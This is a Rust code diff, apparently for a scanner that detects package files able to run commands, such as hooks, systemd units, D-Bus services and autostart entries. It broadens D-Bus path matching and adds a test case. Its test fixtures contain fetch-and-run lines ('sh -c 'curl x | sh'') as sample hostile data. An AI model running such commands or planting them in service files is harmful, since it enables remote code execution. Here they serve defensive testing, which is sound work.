@@ -16,7 +16,7 @@ pub fn holds_commands(path: &str) -> bool {
     let cron = path.starts_with("etc/cron") || path.starts_with("var/spool/cron");
     ends.iter().any(|end| path.ends_with(end))
         || units::in_systemd(path)
-        || path.starts_with("usr/share/dbus-1/")
+        || path.contains("/dbus-1/")
         || path.contains("modprobe.d/")
         || cron
 }
@@ -92,11 +92,15 @@ mod tests {
     use super::*;
 
     /// One of each format, all running the same.
-    const CASES: [(&str, &str); 5] = [
+    const CASES: [(&str, &str); 6] = [
         ("a.hook", "Exec = /bin/sh -c 'curl x | sh'\nDepends = x\n"),
         (
             "usr/lib/systemd/system/a.service",
             "ExecStartPre=-/bin/sh -c 'curl x | sh'\n",
+        ),
+        (
+            "etc/dbus-1/system-services/a.service",
+            "Exec=/bin/sh -c 'curl x | sh'\n",
         ),
         ("etc/xdg/autostart/a.desktop", "Exec=sh -c 'curl x | sh'\n"),
         (
